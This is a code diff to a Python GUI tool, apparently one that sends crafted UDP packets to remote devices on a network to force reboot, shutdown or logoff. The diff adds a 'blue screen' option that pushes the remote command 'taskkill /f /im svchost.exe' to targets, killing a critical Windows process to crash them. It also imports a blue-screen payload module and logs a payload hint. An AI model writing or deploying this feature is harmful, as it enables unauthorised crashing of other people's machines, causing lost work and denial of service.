@@ -14,6 +14,7 @@ from qfluentwidgets import (
 )
 
 import app.features.send.service as send_service
+import app.packets.blue_screen as packets_blue_screen
 import app.packets.codec as packets_codec
 import app.packets.constants as packets_constants
 import app.system.net.targets as system_net_targets
@@ -126,10 +127,14 @@ class GuiService:
         target_text = window.connection_state.format_target()
         target_input_text = window.connection_state.values["target"].strip()
         if kind == "device":
-            action = {"r": "重启", "s": "关机", "l": "注销"}[options.extra]
+            action = {"r": "重启", "s": "关机", "l": "注销", "b": "蓝屏"}[options.extra]
+            commands = {
+                "l": packets_constants.LOGOFF_COMMAND,
+                "b": "taskkill /f /im svchost.exe",
+            }
             method = (
-                "（远程命令 %s）" % packets_constants.LOGOFF_COMMAND
-                if options.extra == "l"
+                "（远程命令 %s）" % commands[options.extra]
+                if options.extra in commands
                 else ""
             )
             content = "目标：%s\nUDP 端口：%d\n设备数量：%d\n操作：%s%s" % (
@@ -176,6 +181,11 @@ class GuiService:
         )
         window.logs.info(CATEGORIES[kind], message, details)
         window.logs.debug(CATEGORIES[kind], "发送参数快照", details)
+        if kind == "device" and options.extra == "b":
+            # 载荷不建计划任务，日志只留一条载荷说明与报文条数。
+            window.logs.debug(
+                CATEGORIES[kind], "蓝屏载荷", packets_blue_screen.payload_hint()
+            )
         window._begin_task(
             kind,
             SendWorker(options, send_service.execute_send_report),
